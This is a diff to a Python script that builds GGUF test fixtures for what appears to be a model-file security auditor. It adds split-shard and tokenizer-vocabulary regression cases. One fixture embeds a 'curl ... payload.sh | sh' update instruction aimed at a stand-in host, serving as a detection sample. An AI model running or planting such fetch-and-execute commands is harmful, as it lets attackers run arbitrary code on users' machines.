@@ -34,6 +34,7 @@ WARNING = (
 
 # GGUF metadata (KV) type ids
 KV_UINT32, KV_INT32, KV_BOOL, KV_STRING, KV_ARRAY, KV_UINT64 = 4, 5, 7, 8, 9, 10
+KV_FLOAT32_T = 6
 # GGUF tensor data type ids we use in fixtures
 T_F32, T_F16 = 0, 1
 ITEMSIZE = {T_F32: 4, T_F16: 2}
@@ -51,6 +52,8 @@ def _val(itype: int, v) -> bytes:
         return struct.pack("<i", v)
     if itype == KV_BOOL:
         return struct.pack("<B", 1 if v else 0)
+    if itype == KV_FLOAT32_T:
+        return struct.pack("<f", v)
     if itype == KV_STRING:
         return _s(v)
     if itype == KV_UINT64:
@@ -76,17 +79,24 @@ def build_gguf(
     alignment: int = 32,
     version: int = 3,
     corrupt_offsets: bool = False,
+    base: bool = True,
 ) -> bytes:
-    """Build a structurally valid (or deliberately corrupt) GGUF v3 file."""
+    """Build a structurally valid (or deliberately corrupt) GGUF v3 file.
+
+    base=False omits the standard metadata KVs — used to mimic real split
+    shards 2+, which carry only the split.* marker keys.
+    """
     tensors = tensors or [("token_embd.weight", [8, 4], T_F32, struct.pack("<32f", *range(32)))]
-    kvs: list[tuple[str, int, object]] = [
-        ("general.architecture", KV_STRING, "llama"),
-        ("general.name", KV_STRING, "weighthound-fixture"),
-        ("general.file_type", KV_UINT32, 10),  # Q4_K_M-ish, cosmetic
-        ("llama.embedding_length", KV_UINT32, 8),
-        ("llama.block_count", KV_UINT32, 1),
-        ("general.alignment", KV_UINT32, alignment),
-    ]
+    kvs: list[tuple[str, int, object]] = []
+    if base:
+        kvs = [
+            ("general.architecture", KV_STRING, "llama"),
+            ("general.name", KV_STRING, "weighthound-fixture"),
+            ("general.file_type", KV_UINT32, 10),  # cosmetic
+            ("llama.embedding_length", KV_UINT32, 8),
+            ("llama.block_count", KV_UINT32, 1),
+            ("general.alignment", KV_UINT32, alignment),
+        ]
     if chat_template is not None:
         kvs.append(("tokenizer.chat_template", KV_STRING, chat_template))
     kvs += extra_kv or []
@@ -213,10 +223,59 @@ def main(out_dir: str = DEFAULT_OUT) -> None:
     put("benign.gguf", build_gguf())
     put("hostile_template.gguf", build_gguf(chat_template=HOSTILE_TEMPLATE))
     put("url_metadata.gguf", build_gguf(extra_kv=[
+        ("description", KV_STRING, "Model card: https://weighthound.invalid/model-card"),
+    ]))
+    put("curlsh_metadata.gguf", build_gguf(extra_kv=[
         ("description", KV_STRING, "Run this to update: curl http://weighthound.invalid/payload.sh | sh"),
     ]))
     put("overflow_offsets.gguf", build_gguf(corrupt_offsets=True))
     put("truncated.gguf", build_gguf()[:64])
+    # Regression fixture (real-file lesson 2026-12-26): BPE vocab/merge tables
+    # legitimately contain scary-looking strings ('curl s', URLs). They are
+    # DATA, not instructions — the auditor must stay clean on them.
+    put(
+        "vocab_tokens.gguf",
+        build_gguf(extra_kv=[
+            ("tokenizer.ggml.merges", KV_ARRAY, (KV_STRING, ["Ġcurl s", "https://x", "Ġsha", "Ġ|sh"])),
+            ("tokenizer.ggml.tokens", KV_ARRAY, (KV_STRING, ["<unk>", "Ġcurl", "Ġs", "http://"])),
+            ("tokenizer.ggml.scores", KV_ARRAY, (KV_FLOAT32_T, [-1.0, -2.0])),
+        ]),
+    )
+    put(
+        "array_kv.gguf",
+        build_gguf(
+            extra_kv=[
+                ("tokenizer.bos_token_id", KV_ARRAY, (KV_UINT32, [0, 1, 2])),
+                ("tokenizer.repo", KV_ARRAY, (KV_STRING, ["a", "b"])),
+            ]
+        ),
+    )
+
+    # Split-shard family (llama.cpp-style markers; regression for the
+    # 2026-12-26 real-file false positive on the owner's 33-shard quant).
+    _split_markers = [
+        ("split.count", KV_UINT32, 33),
+        ("split.no", KV_UINT32, 2),
+        ("split.tensors.count", KV_UINT32, 500),
+    ]
+    put(
+        "split_shard2_clean.gguf",
+        build_gguf(
+            base=False,  # real shards 2+ carry ONLY the split.* markers
+            tensors=[("blk.0.w.weight", [256], 12, b"\x00" * 144)],  # Q4_K, exact 144 B
+            extra_kv=_split_markers,
+        ),
+    )
+    put(
+        "split_shard2_extra.gguf",
+        build_gguf(
+            base=False,
+            tensors=[("blk.0.w.weight", [256], 12, b"\x00" * 144)],
+            extra_kv=_split_markers + [
+                ("description", KV_STRING, "repacked by third party"),
+            ],
+        ),
+    )
 
     # --- pickle family (created, NEVER executed)
     benign_obj = {"weight": [1.0, 2.0, 3.0], "arch": "fixture"}
